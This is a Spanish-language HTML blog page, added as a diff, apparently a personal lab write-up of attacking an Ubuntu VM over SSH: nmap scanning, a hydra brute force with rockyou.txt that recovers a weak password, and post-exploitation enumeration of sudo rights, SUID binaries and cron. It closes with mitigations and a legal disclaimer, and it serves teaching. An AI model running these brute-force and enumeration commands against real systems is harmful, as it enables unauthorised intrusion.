@@ -1,0 +1,492 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Laboratorio Propio: SSH &amp; Post-Explotacion en Ubuntu | 0xBlackCanary</title>
+<meta name="description" content="Laboratorio propio de intrusión controlada: preparación de víctima Ubuntu con SSH, reconocimiento con nmap, fuerza bruta con hydra y enumeración de post-explotación.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@400;700;900&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --green: #1aff8c;
+    --green-dim: #0d7a52;
+    --blue: #00cfff;
+    --fuchsia: #cc44ff;
+    --bg: #05070a;
+    --panel: #0a0e14;
+    --code-bg: #060a08;
+    --border: #16301f;
+    --text: #c8e8d4;
+    --text-dim: #5a8a70;
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 15px;
+    line-height: 1.7;
+  }
+
+  body::before {
+    content: '';
+    position: fixed;
+    inset: 0;
+    background: repeating-linear-gradient(0deg, transparent, transparent 2px, rgba(26,255,140,0.012) 2px, rgba(26,255,140,0.012) 4px);
+    pointer-events: none;
+    z-index: 999;
+  }
+
+  header {
+    text-align: center;
+    padding: 48px 20px 36px;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .badge-tag {
+    display: inline-block;
+    border: 1px solid var(--fuchsia);
+    color: var(--fuchsia);
+    font-size: 11px;
+    letter-spacing: 3px;
+    padding: 4px 14px;
+    margin-bottom: 20px;
+  }
+
+  h1 {
+    font-family: 'Orbitron', monospace;
+    font-weight: 900;
+    font-size: clamp(24px, 4.6vw, 40px);
+    color: var(--green);
+    text-shadow: 0 0 10px var(--green-dim), 0 0 30px rgba(26,255,140,0.2);
+    letter-spacing: 1px;
+    margin-bottom: 14px;
+  }
+
+  header .subtitle {
+    color: var(--blue);
+    font-size: 13px;
+    letter-spacing: 1.5px;
+    max-width: 640px;
+    margin: 0 auto;
+  }
+
+  .container {
+    max-width: 880px;
+    margin: 0 auto;
+    padding: 36px 20px 60px;
+  }
+
+  .intro-box {
+    border: 1px solid var(--blue);
+    background: #040a0d;
+    padding: 20px 24px;
+    margin-bottom: 40px;
+    position: relative;
+  }
+  .intro-box::before {
+    content: '//';
+    position: absolute;
+    top: -11px; left: 18px;
+    background: var(--bg);
+    color: var(--fuchsia);
+    padding: 0 8px;
+    font-family: 'Orbitron', monospace;
+  }
+  .intro-box p { color: var(--blue); margin-bottom: 8px; }
+  .intro-box p:last-child { margin-bottom: 0; }
+  .intro-box .tags { margin-top: 14px; display: flex; flex-wrap: wrap; gap: 8px; }
+  .intro-box .tag {
+    border: 1px solid var(--green-dim);
+    color: var(--green);
+    font-size: 12px;
+    padding: 3px 10px;
+  }
+
+  section.phase { margin-bottom: 44px; }
+
+  .phase-title {
+    font-family: 'Orbitron', monospace;
+    font-size: 18px;
+    color: var(--fuchsia);
+    text-shadow: 0 0 8px rgba(204,68,255,0.35);
+    border-left: 4px solid var(--fuchsia);
+    padding: 8px 0 8px 16px;
+    margin-bottom: 18px;
+    background: linear-gradient(90deg, rgba(204,68,255,0.06), transparent 60%);
+  }
+
+  h3 {
+    color: var(--blue);
+    font-size: 15px;
+    margin: 22px 0 8px;
+  }
+
+  p { margin-bottom: 12px; }
+
+  code.inline {
+    background: rgba(26,255,140,0.08);
+    color: var(--green);
+    padding: 1px 6px;
+    border-radius: 2px;
+    font-size: 0.92em;
+  }
+
+  .cmd {
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--green);
+    color: var(--green);
+    font-size: 13.5px;
+    padding: 10px 14px;
+    margin: 12px 0;
+    overflow-x: auto;
+    white-space: pre;
+  }
+  .cmd::before { content: '$ '; color: var(--fuchsia); }
+
+  .terminal-block {
+    background: #1a0820;
+    border: 1px solid #3a1548;
+    color: #e8c8f8;
+    font-size: 12.5px;
+    padding: 12px 16px;
+    margin: 12px 0;
+    overflow-x: auto;
+    white-space: pre;
+    border-radius: 3px;
+  }
+  .terminal-block .ok { color: var(--green); }
+  .terminal-block .warn { color: #ffdd44; }
+  .terminal-block .prompt { color: var(--blue); }
+  .terminal-block .fail { color: #ff5566; }
+
+  .terminal-block-dark {
+    background: #0d1420;
+    border: 1px solid #1d3a52;
+    color: #b8e0f8;
+    font-size: 12px;
+    padding: 12px 16px;
+    margin: 12px 0;
+    overflow-x: auto;
+    white-space: pre;
+    border-radius: 3px;
+  }
+  .terminal-block-dark .cyan { color: var(--blue); }
+  .terminal-block-dark .green { color: var(--green); }
+
+  .param-list { margin: 14px 0; }
+  .param-list .param {
+    margin-bottom: 8px;
+    padding-left: 12px;
+    border-left: 2px solid var(--green-dim);
+  }
+  .param-list code.inline { margin-right: 6px; }
+
+  .nota {
+    border: 1px solid #5a4a10;
+    border-left: 3px solid #ffdd44;
+    background: rgba(255,221,68,0.04);
+    padding: 10px 14px;
+    margin: 14px 0;
+    font-size: 13px;
+    color: #d9d2a3;
+  }
+
+  .conclusion {
+    border: 1px solid var(--blue);
+    background: #040a0d;
+    padding: 20px 24px;
+  }
+  .conclusion p { color: var(--text); margin-bottom: 0; }
+  .conclusion strong { color: var(--green); }
+
+  .aviso {
+    margin-top: 40px;
+    border: 1px solid #5a4a10;
+    border-left: 3px solid #ffdd44;
+    background: rgba(255,221,68,0.04);
+    padding: 16px 20px;
+  }
+  .aviso h2 { color: #ffdd44; font-size: 14px; margin-bottom: 8px; font-family: 'Orbitron', monospace; }
+  .aviso p { color: #d9d2a3; font-size: 12.5px; margin-bottom: 0; }
+
+  footer {
+    text-align: center;
+    padding: 24px 20px 40px;
+    border-top: 1px solid var(--border);
+    font-size: 12px;
+    color: var(--text-dim);
+  }
+
+  @media (max-width: 600px) {
+    .container { padding: 28px 14px 48px; }
+    .cmd, .terminal-block, .terminal-block-dark { font-size: 11.5px; }
+  }
+
+  @media (prefers-reduced-motion: reduce) {
+    * { animation: none !important; }
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="badge-tag">LABORATORIO PROPIO // SSH WRITEUP</div>
+  <h1>Laboratorio Propio: SSH &amp; Post-Explotación en Ubuntu</h1>
+  <div class="subtitle">KALI LINUX · UBUNTU 24.04 · NMAP · HYDRA · SSH · POST-EXPLOITATION · BLUE TEAM LOGS</div>
+</header>
+
+<div class="container">
+
+  <div class="intro-box">
+    <p>En este laboratorio práctico simulamos un escenario completo de intrusión en entorno controlado: desde la preparación de una máquina víctima en Ubuntu 24.04 con usuarios configurados con contraseñas débiles, hasta el reconocimiento de red, ataque de fuerza bruta sobre el servicio SSH desde Kali Linux y la posterior fase de enumeración interna para buscar vías de escalada de privilegios.</p>
+    <div class="tags">
+      <span class="tag">KALI LINUX</span>
+      <span class="tag">UBUNTU 24.04</span>
+      <span class="tag">NMAP</span>
+      <span class="tag">HYDRA</span>
+      <span class="tag">SSH</span>
+      <span class="tag">BLUE TEAM</span>
+    </div>
+  </div>
+
+  <section class="phase">
+    <div class="phase-title">[01] Preparación del Entorno Víctima (Ubuntu)</div>
+
+    <p>Para comenzar, obtenemos de forma rápida la dirección IP asignada a nuestra máquina Ubuntu utilizando un comando corto que devuelve únicamente la IP sin texto adicional:</p>
+
+    <div class="cmd">hostname -I</div>
+
+    <div class="terminal-block"><span class="prompt">atu@atu-VirtualBox:~/Escritorio$</span> hostname -I
+<span class="ok">10.0.2.3</span></div>
+
+    <p>(Resultado: <code class="inline">10.0.2.3</code>)</p>
+
+    <h3>Instalación y Activación del Servicio SSH</h3>
+    <p>Instalamos el servidor OpenSSH, habilitamos su arranque automático y verificamos el estado del servicio:</p>
+
+    <div class="cmd">sudo apt update &amp;&amp; sudo apt install openssh-server -y
+sudo systemctl enable --now ssh
+sudo systemctl status ssh</div>
+
+    <div class="terminal-block">● ssh.service - OpenBSD Secure Shell server
+     Loaded: loaded (/usr/lib/systemd/system/ssh.service; enabled; preset: enabled)
+     <span class="ok">Active: active (running)</span> since Sun 2026-12-27 17:52:30 CET; 42min ago
+TriggeredBy: ● ssh.socket
+       Docs: man:sshd(8)
+             man:sshd_config(5)
+    Process: 48258 ExecStartPre=/usr/sbin/sshd -t (code=exited, status=0/SUCCESS)
+   Main PID: 48259 (sshd)
+      Tasks: 1 (limit: 4601)
+     Memory: 1.8M (peak: 71.8M)
+        CPU: 1min 48.933s
+     CGroup: /system.slice/ssh.service
+             └─48259 "sshd: /usr/sbin/sshd -D [listener] 0 of 10-100 startups"
+
+dic 27 18:24:30 atu-VirtualBox sshd[49023]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=10.0.2.4 user=auditor1
+dic 27 18:24:30 atu-VirtualBox sshd[49024]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=10.0.2.4 user=auditor1
+dic 27 18:24:30 atu-VirtualBox sshd[49022]: <span class="ok">Accepted password for auditor1 from 10.0.2.4 port 57668 ssh2</span>
+dic 27 18:24:30 atu-VirtualBox sshd[49022]: session opened for user auditor1(uid=1001) by auditor1(uid=0)
+dic 27 18:24:32 atu-VirtualBox sshd[49023]: <span class="fail">Failed password for auditor1 from 10.0.2.4 port 57676 ssh2</span>
+dic 27 18:24:32 atu-VirtualBox sshd[49023]: <span class="fail">Failed password for auditor1 from 10.0.2.4 port 57658 ssh2</span>
+dic 27 18:24:32 atu-VirtualBox sshd[49024]: <span class="fail">Failed password for auditor1 from 10.0.2.4 port 57682 ssh2</span>
+dic 27 18:24:33 atu-VirtualBox sshd[49023]: Connection closed by authenticating user auditor1 10.0.2.4 port 57676 [preauth]
+dic 27 18:24:33 atu-VirtualBox sshd[49023]: Connection closed by authenticating user auditor1 10.0.2.4 port 57658 [preauth]
+dic 27 18:24:33 atu-VirtualBox sshd[49024]: Connection closed by authenticating user auditor1 10.0.2.4 port 57682 [preauth]</div>
+
+    <p>La captura de estado destaca que, además de confirmar que el servicio quedó activo (<code class="inline">active (running)</code>), en la salida de <code class="inline">systemctl status ssh</code> quedan registrados los eventos de autenticación (<code class="inline">pam_unix(sshd:auth)</code>), mostrando cómo el demonio SSH detecta múltiples intentos fallidos desde la IP atacante (10.0.2.4) hasta que se produce el acceso exitoso con <code class="inline">auditor1</code> (perspectiva Blue Team / análisis de logs).</p>
+  </section>
+
+  <section class="phase">
+    <div class="phase-title">[02] Fase de Reconocimiento y Enumeración (Kali Linux)</div>
+
+    <p>Desde nuestra máquina atacante (Kali Linux), verificamos en primer lugar la conectividad ICMP frente a la máquina víctima:</p>
+
+    <div class="cmd">ping -c 4 10.0.2.3</div>
+
+    <p>Realizamos un <code class="inline">ping</code> para verificar que hay respuesta de la máquina víctima.</p>
+
+    <div class="terminal-block-dark"><span class="cyan">┌──(kali㉿kali)-[~]
+└─$</span> ping 10.0.2.3
+PING 10.0.2.3 (10.0.2.3) 56(84) bytes of data.
+64 bytes from 10.0.2.3: icmp_seq=1 ttl=64 time=2.15 ms
+64 bytes from 10.0.2.3: icmp_seq=2 ttl=64 time=1.99 ms
+64 bytes from 10.0.2.3: icmp_seq=3 ttl=64 time=1.67 ms
+^C
+--- 10.0.2.3 ping statistics ---
+3 packets transmitted, 3 received, 0% packet loss, time 2009ms
+rtt min/avg/max/mdev = 1.671/1.934/2.146/0.197 ms</div>
+
+    <h3>Escaneo Completo de Puertos con Nmap</h3>
+    <p>A continuación, ejecutamos un escaneo agresivo con <code class="inline">nmap</code>.</p>
+
+    <div class="nota">Este tipo de escaneo a alta velocidad solo debe realizarse en entornos controlados o laboratorios; en auditorías reales los escaneos deben ser quirúrgicos para no bloquear servicios ni alertar a los sistemas de defensa.</div>
+
+    <h3 style="color:var(--fuchsia); font-size:13px;">Desglose de parámetros utilizados</h3>
+    <div class="param-list">
+      <div class="param"><code class="inline">-p-</code> Escaneo de los 65.535 puertos TCP.</div>
+      <div class="param"><code class="inline">--open</code> Muestra únicamente los puertos abiertos.</div>
+      <div class="param"><code class="inline">-sS</code> Escaneo SYN Stealth para determinar el estado de los puertos sin completar el handshake TCP.</div>
+      <div class="param"><code class="inline">-sC</code> Ejecuta los scripts por defecto del motor NSE (Nmap Scripting Engine).</div>
+      <div class="param"><code class="inline">-sV</code> Detecta las versiones exactas de los servicios activos.</div>
+      <div class="param"><code class="inline">--min-rate 5000</code> Establece una velocidad mínima de envío de 5.000 paquetes por segundo.</div>
+      <div class="param"><code class="inline">-vvv</code> Nivel máximo de verbosidad para mostrar resultados en tiempo real.</div>
+      <div class="param"><code class="inline">-n</code> Desactiva la resolución DNS para acelerar el escaneo.</div>
+      <div class="param"><code class="inline">-Pn</code> Omite el descubrimiento de host previo (asume que el objetivo está activo).</div>
+      <div class="param"><code class="inline">-oN Escaneo</code> Guarda la salida en formato normal dentro del archivo Escaneo.</div>
+    </div>
+
+    <div class="cmd">sudo nmap -p- --open -sS -sC -sV --min-rate 5000 -vvv -n -Pn 10.0.2.3 -oN Escaneo</div>
+
+    <div class="terminal-block-dark"><span class="cyan">┌──(kali㉿kali)-[~]
+└─$</span> sudo nmap -p- --open -sS -sC -sV --min-rate 5000 -vvv -n -Pn 10.0.2.3 -oN Escaneo
+[sudo] password for kali:
+Host discovery disabled (-Pn). All addresses will be marked 'up' and scan times may be slower.
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-27 12:37 -0500
+Discovered open port 22/tcp on 10.0.2.3
+Nmap scan report for 10.0.2.3
+Host is up, received arp-response (0.0030s latency).
+Not shown: 65534 filtered tcp ports (no-response), 12889 closed tcp ports (reset)
+
+<span class="green">PORT   STATE SERVICE REASON  VERSION
+22/tcp open  ssh     syn-ack ttl 64 OpenSSH 9.6p1 Ubuntu 3ubuntu13.20 (Ubuntu Linux; protocol 2.0)</span>
+| ssh-hostkey:
+|   256 ...ECDSA
+|_  256 ...ED25519
+MAC Address: 08:00:27:8F:C3:40 (Oracle VirtualBox virtual NIC)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Nmap done: 1 IP address (1 host up) scanned in 60.09 seconds
+           Raw packets sent: 124423 (5.475MB) | Rcvd: 12893 (515.720KB)</div>
+
+    <p>Los resultados confirman que el puerto <strong style="color:var(--green)">22/tcp (SSH)</strong> se encuentra abierto.</p>
+  </section>
+
+  <section class="phase">
+    <div class="phase-title">[03] Fase de Explotación (Acceso Inicial)</div>
+
+    <p>Con el servicio SSH identificado, lanzamos un ataque de fuerza bruta con <code class="inline">hydra</code> utilizando el usuario <code class="inline">auditor1</code>, el diccionario <code class="inline">rockyou.txt</code> y limitando a 4 hilos paralelos (<code class="inline">-t 4</code>) para evitar el bloqueo del servicio:</p>
+
+    <div class="cmd">hydra -l auditor1 -P /usr/share/wordlists/rockyou.txt ssh://10.0.2.3 -t 4</div>
+
+    <div class="terminal-block-dark"><span class="cyan">┌──(kali㉿kali)-[~]
+└─$</span> hydra -l auditor1 -P /usr/share/wordlists/rockyou.txt ssh://10.0.2.3 -t 4
+Hydra v9.7 (c) 2023 by van Hauser/THC &amp; David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these ***** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-27 12:43:21
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 14344399 login tries (l:1/p:14344399), ~3586100 tries per task
+[DATA] attacking ssh://10.0.2.3:22/
+<span class="green">[22][ssh] host: 10.0.2.3   login: auditor1   password: 123456
+1 of 1 target successfully completed, 1 valid password found</span>
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-27 12:43:27</div>
+
+    <p><code class="inline">hydra</code> refleja el flujo real de autenticación y logra comprometer rápidamente las credenciales (<code class="inline">auditor1 : 123456</code>) debido a la debilidad de la contraseña configurada; con una contraseña robusta, este ataque habría requerido mucho más tiempo o resultado inviable.</p>
+  </section>
+
+  <section class="phase">
+    <div class="phase-title">[04] Post-Explotación y Enumeración Interna</div>
+
+    <p>Completada la fase de acceso inicial, nos conectamos de forma remota desde Kali Linux mediante SSH:</p>
+
+    <div class="cmd">ssh auditor1@10.0.2.3</div>
+
+    <div class="terminal-block-dark"><span class="cyan">┌──(kali㉿kali)-[~]
+└─$</span> ssh auditor1@10.0.2.3
+The authenticity of host '10.0.2.3 (10.0.2.3)' can't be established.
+ED25519 key fingerprint is: SHA256:WJnBen9P1Vtuo+35D4Rc7a5qszf2Xbwqtabl0sPW3is
+This key is not known by any other names.
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added '10.0.2.3' (ED25519) to the list of known hosts.
+auditor1@10.0.2.3's password:
+Welcome to Ubuntu 24.04.3 LTS (GNU/Linux 6.14.0-37-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/pro
+
+58 actualizaciones de seguridad adicionales se pueden aplicar con ESM Apps.
+
+*** Es necesario reiniciar el sistema ***
+auditor1@atu-VirtualBox:~$ </div>
+
+    <p>Una vez dentro del sistema como <code class="inline">auditor1</code>, comenzamos la enumeración local para buscar posibles vectores de escalada de privilegios hacia root:</p>
+
+    <h3>A. Comprobación de Privilegios Sudo</h3>
+
+    <div class="cmd">sudo -l</div>
+
+    <div class="terminal-block"><span class="prompt">auditor1@atu-VirtualBox:~$</span> sudo -l
+[sudo] contraseña para auditor1:
+<span class="fail">Lo sentimos, el usuario auditor1 no puede ejecutar sudo en atu-VirtualBox.</span>
+auditor1@atu-VirtualBox:~$ </div>
+
+    <p>Dado que en la configuración previa del laboratorio únicamente otorgamos permisos administrativos a <code class="inline">auditor2</code> y no a <code class="inline">auditor1</code>, comprobamos cómo responde el sistema cuando un usuario estándar intenta listar privilegios sin estar en el archivo <code class="inline">/etc/sudoers</code> (el usuario no tiene permisos para ejecutar sudo).</p>
+
+    <h3>B. Búsqueda de Binarios con Bit SUID Activo</h3>
+    <p>Buscamos archivos ejecutables en todo el sistema que tengan el bit SUID (4000) activado, otra vía clásica de escalada en Linux:</p>
+
+    <div class="cmd">find / -perm -4000 -type f 2>/dev/null</div>
+
+    <div class="terminal-block"><span class="prompt">auditor1@atu-VirtualBox:~$</span> find / -perm -4000 -type f 2>/dev/null
+/usr/sbin/pppd
+/usr/bin/fusermount3
+/usr/bin/chsh
+/usr/bin/vmware-user-suid-wrapper
+/usr/bin/mount
+/usr/bin/newgrp
+/usr/bin/gpasswd
+/usr/bin/passwd
+/usr/bin/sudo
+/usr/bin/pkexec
+/usr/bin/su
+/usr/bin/umount
+/usr/bin/chfn
+/usr/lib/xorg/Xorg.wrap
+/usr/lib/polkit-1/polkit-agent-helper-1
+/usr/lib/openssh/ssh-keysign
+/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+/opt/VBoxGuestAdditions-7.2.2/bin/VBoxDRMClient
+auditor1@atu-VirtualBox:~$ </div>
+
+    <h3>C. Revisión de Tareas Programadas (Cron)</h3>
+    <p>Inspeccionamos el archivo principal de tareas programadas del sistema en busca de scripts ejecutados periódicamente como root que pudieran ser modificables:</p>
+
+    <div class="cmd">cat /etc/crontab</div>
+
+    <div class="terminal-block"><span class="prompt">auditor1@atu-VirtualBox:~$</span> cat /etc/crontab
+# /etc/crontab: system-wide crontab
+SHELL=/bin/sh
+#PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+
+17 *    * * *   root    cd / &amp;&amp; run-parts --report /etc/cron.hourly
+25 6    * * *   root    test -x /usr/sbin/anacron || { cd / &amp;&amp; run-parts --report /etc/cron.daily; }
+47 6    * * 7   root    test -x /usr/sbin/anacron || { cd / &amp;&amp; run-parts --report /etc/cron.weekly; }
+52 6    1 * *   root    test -x /usr/sbin/anacron || { cd / &amp;&amp; run-parts --report /etc/cron.monthly; }
+#
+auditor1@atu-VirtualBox:~$ </div>
+
+    <p>No se identificaron scripts de cron modificables ni binarios SUID no estándar que ofrecieran una vía inmediata de escalada a root en esta configuración.</p>
+  </section>
+
+  <div class="conclusion">
+    <p><strong>Conclusión:</strong> este laboratorio demuestra cómo una única contraseña débil expuesta en un servicio de acceso remoto como SSH permite a un atacante obtener presencia inicial dentro del sistema, incluso cuando el servidor cuenta con una configuración limpia sin vectores triviales de escalada inmediata. Para mitigar este riesgo en entornos reales es imprescindible aplicar políticas de contraseñas robustas, deshabilitar el acceso SSH mediante contraseña en favor de claves criptográficas (<strong>SSH Keys</strong>) y monitorizar activamente los registros de autenticación (<strong>auth.log / sshd</strong>).</p>
+  </div>
+
+  <div class="aviso">
+    <h2>⚠️ Aviso legal y ético</h2>
+    <p>Este contenido tiene fines exclusivamente divulgativos y educativos, realizado en un entorno de laboratorio propio (VirtualBox) con máquinas y usuarios creados por la autora. Aplicar estas técnicas sobre sistemas ajenos sin autorización expresa y por escrito puede constituir delito según la legislación aplicable. La autora no se hace responsable del uso indebido de esta información.</p>
+  </div>
+
+</div>
+
+<footer>
+  [ 0xBlackCanary // NODE_ID: UNKNOWN // STATUS: OFFLINE // 2026 ]
+</footer>
+
+</body>
+</html>
